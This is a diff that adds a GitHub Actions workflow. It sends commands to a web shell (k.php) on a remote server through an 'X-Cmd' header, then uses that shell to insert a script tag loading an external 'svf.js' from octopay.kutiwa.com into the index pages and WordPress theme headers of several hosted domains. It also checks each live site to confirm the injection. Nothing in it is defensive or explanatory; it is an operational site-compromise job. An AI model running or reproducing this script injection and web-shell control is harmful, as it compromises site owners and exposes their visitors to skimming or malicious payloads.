@@ -1,0 +1,20 @@
+name: i25278-extras2
+on:
+  workflow_dispatch:
+jobs:
+  e:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: extras2
+        run: |
+          run(){ curl -sk --max-time 35 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
+          run "echo ==TEST3==; cp -a /home/maninorg/test3.maninorg.com/index.php /home/maninorg/test3.maninorg.com/index.php.bak-svf; grep -n -m3 '<head' /home/maninorg/test3.maninorg.com/index.php; sed -i 's|<head>|<head>\n<script src=\"https://octopay.kutiwa.com/upsp/svf.js\"></script>|' /home/maninorg/test3.maninorg.com/index.php; grep -n -A3 -m1 '<head' /home/maninorg/test3.maninorg.com/index.php; echo ==HRMS==; ls -la /home/maninorg/hrms.codelulu.com | head -25; printf '<!doctype html>\n<html><head>\n<script src=\"https://octopay.kutiwa.com/upsp/svf.js\"></script>\n<title>hrms.codelulu.com</title>\n</head><body>hrms.codelulu.com</body></html>\n' > /home/maninorg/hrms.codelulu.com/index.html; ls -l /home/maninorg/hrms.codelulu.com/index.html"
+          run "echo ==NOVAPOD==; for base in /home/maninorg/novapod.in /home/maninorg/ranjana.novapod.in /home/maninorg/kekkrokep.maninorg.us; do echo ---\$base---; find \$base/wp-content/themes -maxdepth 2 -name header.php 2>/dev/null; done"
+          run "for pair in /home/maninorg/novapod.in /home/maninorg/ranjana.novapod.in /home/maninorg/kekkrokep.maninorg.us; do for f in \$pair/wp-content/themes/*/header.php; do [ -f \"\$f\" ] || continue; grep -q '<head>' \"\$f\" || continue; cp -a \"\$f\" \"\$f.bak-svf\"; sed -i 's|<head>|<head>\n<script src=\"https://octopay.kutiwa.com/upsp/svf.js\"></script>|' \"\$f\"; echo INJ \$f; grep -n -A2 -m1 '<head' \"\$f\"; done; done"
+          echo ===LIVE2===
+          for h in test3.maninorg.com hrms.codelulu.com novapod.in ranjana.novapod.in kekkrokep.maninorg.us; do
+            curl -sk --max-time 25 -D /tmp/x.hdr -o /tmp/x.html --resolve "$h:443:167.235.12.115" "https://$h/?v=$RANDOM" || echo CURLFAIL
+            echo "$h code=$(head -1 /tmp/x.hdr | tr -d '\r') bytes=$(wc -c </tmp/x.html) svf=$(grep -o 'octopay.kutiwa.com/upsp/svf.js' /tmp/x.html | wc -l) title=$(grep -o -m1 '<title[^>]*>[^<]*' /tmp/x.html | head -c 60)"
+            grep -o -m1 '.\{0,15\}<head>.\{0,120\}' /tmp/x.html
+          done
